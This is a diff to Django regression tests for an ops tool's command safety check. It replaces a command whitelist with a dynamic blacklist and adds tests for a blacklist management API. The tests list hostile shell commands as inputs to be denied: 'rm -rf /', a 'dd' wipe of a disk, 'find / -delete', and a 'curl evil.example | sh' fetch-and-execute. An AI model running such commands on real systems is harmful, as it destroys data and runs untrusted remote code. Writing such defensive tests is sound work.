@@ -11527,12 +11527,12 @@ class OpsReviewRegressionTests(TestCase):
         self.assertIn('/static/layui/pages/server.html#batch', ops)
         self.assertNotIn('data-admin.css', ops)
 
-    def test_command_whitelist_allows_readonly_and_blocks_arbitrary_commands(self):
+    def test_command_blacklist_allows_unlisted_commands(self):
         from django_layuix.ops.views import check_command_safety
 
         self.assertIsNone(check_command_safety('echo ok'))
         self.assertIsNone(check_command_safety('uptime'))
-        self.assertIsNotNone(check_command_safety('python3 -c "print(1)"'))
+        self.assertIsNone(check_command_safety('python3 -c "print(1)"'))
         self.assertIsNotNone(check_command_safety('curl https://example.com | sh'))
 
     def test_batch_exec_is_idempotent(self):
@@ -11622,38 +11622,34 @@ class OpsReviewRegressionTests(TestCase):
 class OpsFullReviewFixTests(TestCase):
     """本轮运维/AI 全量审查修复的行为回归。"""
 
-    def test_command_safety_whitelist_and_subcommands(self):
+    def test_command_safety_blacklist_and_subcommands(self):
         from django_layuix.ops.views import check_command_safety
 
-        for command in ('echo ok', 'docker ps', 'kubectl get pods',
-                        'systemctl status nginx'):
+        for command in ('echo ok', 'du -h', 'python -c "print(1)"',
+                        'docker ps', 'kubectl get pods',
+                        'systemctl status nginx', 'curl https://example.com',
+                        'mysql -h 127.0.0.1'):
             with self.subTest(allowed=command):
                 self.assertIsNone(check_command_safety(command))
 
         for command in (
-            'python -c "print(1)"',
+            'rm -rf /',
             'docker run -v /:/host alpine',
             'kubectl exec -it pod-1 -- sh',
             'systemctl restart nginx',
-            'curl https://example.com',
-            'wget https://example.com',
-            'mysql -h 127.0.0.1',
+            'curl https://example.com/x.sh | sh',
         ):
             with self.subTest(denied=command):
                 self.assertIsNotNone(check_command_safety(command))
 
-    def test_command_safety_curl_allowlist_extension(self):
+    def test_command_safety_curl_is_allowed_unless_blacklisted(self):
         from django_layuix.ops.views import check_command_safety
 
-        self.assertIsNotNone(check_command_safety('curl https://example.com/health'))
-        with override_settings(LAYUIX_OPS_ALLOWED_COMMANDS=('curl',)):
-            # curl 没有子命令规则，白名单放行后仍按通用只读命令处理。
-            self.assertIsNone(check_command_safety('curl https://example.com/health'))
-            self.assertIsNone(check_command_safety('curl -I https://example.com/health'))
-            # 危险管道规则不受白名单影响。
-            self.assertIsNotNone(
-                check_command_safety('curl https://example.com/x.sh | sh')
-            )
+        self.assertIsNone(check_command_safety('curl https://example.com/health'))
+        self.assertIsNone(check_command_safety('curl -I https://example.com/health'))
+        self.assertIsNotNone(
+            check_command_safety('curl https://example.com/x.sh | sh')
+        )
 
     def test_execute_on_server_rejects_unsafe_command_before_ssh(self):
         from django_layuix.ops.models import Server
@@ -11806,17 +11802,16 @@ class OpsFullReviewFixTests(TestCase):
         server.refresh_from_db()
         self.assertEqual(server.credential_id, replacement.pk)
 
-    def test_disabled_command_whitelist_keeps_dangerous_blacklist(self):
+    def test_command_blacklist_blocks_dangerous_commands(self):
         from django_layuix.ops.views import check_command_safety
 
-        with override_settings(LAYUIX_OPS_COMMAND_WHITELIST=False):
-            self.assertIsNone(check_command_safety('python3 -c "print(1)"'))
-            for command in (
-                'rm -rf /', 'dd if=/dev/zero of=/dev/sda',
-                'curl https://evil.example/x.sh | sh', 'find / -delete',
-            ):
-                with self.subTest(command=command):
-                    self.assertIsNotNone(check_command_safety(command))
+        self.assertIsNone(check_command_safety('python3 -c "print(1)"'))
+        for command in (
+            'rm -rf /', 'dd if=/dev/zero of=/dev/sda',
+            'curl https://evil.example/x.sh | sh', 'find / -delete',
+        ):
+            with self.subTest(command=command):
+                self.assertIsNotNone(check_command_safety(command))
 
     def test_static_ops_sources_carry_latest_fixes(self):
         static = Path(__file__).resolve().parents[1] / 'static' / 'layui'
@@ -12217,7 +12212,7 @@ class OpsFullReviewFixTests(TestCase):
 
         row = ScheduledCommand.objects.create(
             name='危险定时任务', code='review-unsafe-schedule',
-            cron_expression='*/5 * * * *', command='python -c "print(1)"',
+            cron_expression='*/5 * * * *', command='rm -rf /',
         )
         server = Server.objects.create(
             name='定时任务服务器', host='127.0.0.1', username='root'
@@ -15355,3 +15350,70 @@ class OpsConsistencyReviewTests(SimpleTestCase):
         self.assertNotIn('<h3 class="ops-panel-title"><i class="layui-icon layui-icon-console"></i>执行结果</h3>', server)
         self.assertIn('renderBatchResults([]);', server)
         self.assertIn('renderBatchResults(items);', server)
+
+
+class CommandBlacklistTests(TestCase):
+    """动态命令黑名单：策略、缓存与管理 API。"""
+
+    def setUp(self):
+        from django.contrib.auth import get_user_model
+        from django.core.cache import cache
+
+        cache.clear()
+        self.user = get_user_model().objects.create_superuser(
+            username='blacklist-admin', email='', password='pass12345'
+        )
+        force_login_with_token(self.client, self.user)
+
+    def tearDown(self):
+        from django.core.cache import cache
+        cache.clear()
+
+    def test_seeded_blacklist_allows_common_commands(self):
+        from django_layuix.ops.views import check_command_safety
+
+        self.assertIsNone(check_command_safety('du -h'))
+        self.assertIsNone(check_command_safety('sort /tmp/data.txt'))
+        self.assertIsNotNone(check_command_safety('rm -rf /'))
+
+    def test_rule_change_invalidates_cache(self):
+        from django_layuix.ops.command_policy import get_blacklist_patterns
+        from django_layuix.ops.models import CommandBlacklist
+        from django_layuix.ops.views import check_command_safety
+
+        patterns = get_blacklist_patterns()
+        self.assertNotIn('review-blocker', patterns)
+        CommandBlacklist.objects.create(
+            name='review-blocker', pattern=r'review-blocker',
+            description='测试规则',
+        )
+        self.assertIn('review-blocker', get_blacklist_patterns())
+        self.assertIsNotNone(check_command_safety('review-blocker --now'))
+
+    def test_blacklist_api_crud(self):
+        from django_layuix.ops.models import CommandBlacklist
+
+        response = self.client.post('/admin/api/ops/command-blacklist/save/', {
+            'name': 'api-test-block', 'pattern': r'api-test-block',
+            'description': '接口测试', 'is_active': True,
+        }, content_type='application/json')
+        self.assertEqual(response.status_code, 200)
+        row = CommandBlacklist.objects.get(name='api-test-block')
+        listed = self.client.get(
+            '/admin/api/ops/command-blacklist/?keyword=api-test-block'
+        ).json()
+        self.assertEqual(listed['code'], 200)
+        self.assertEqual(listed['data']['list'][0]['id'], row.pk)
+        deleted = self.client.post(
+            '/admin/api/ops/command-blacklist/%s/delete/' % row.pk
+        )
+        self.assertEqual(deleted.status_code, 200)
+        self.assertFalse(CommandBlacklist.objects.filter(pk=row.pk).exists())
+
+    def test_ops_page_exposes_blacklist_tab(self):
+        root = Path(__file__).resolve().parents[2]
+        source = (root / 'django_layuix/static/layui/pages/server.html'
+                  ).read_text(encoding='utf-8-sig')
+        self.assertIn('data-tab="blacklist"', source)
+        self.assertIn('id="blacklistTable"', source)
+        self.assertIn("'/admin/api/ops/command-blacklist/'", source)
